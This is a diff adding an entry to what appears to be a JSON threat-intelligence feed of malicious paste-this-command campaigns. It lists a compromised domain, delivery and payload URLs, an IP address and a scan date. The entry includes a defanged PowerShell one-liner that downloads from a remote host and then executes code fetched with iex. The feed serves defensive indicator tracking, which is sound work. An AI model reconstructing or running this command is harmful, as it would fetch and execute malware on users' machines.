@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "www.jscsecurity.com.my",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "103.6.198.17"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxk8m35c079g0oml37l900v8",
+    "ScannedAt": "2026-12-12T09:53:37.989000+00:00"
+  },
+  {
     "UrlDomain": "hospitalsierramadre.com",
     "DeliveryUrl": [
       "verification-code.com"
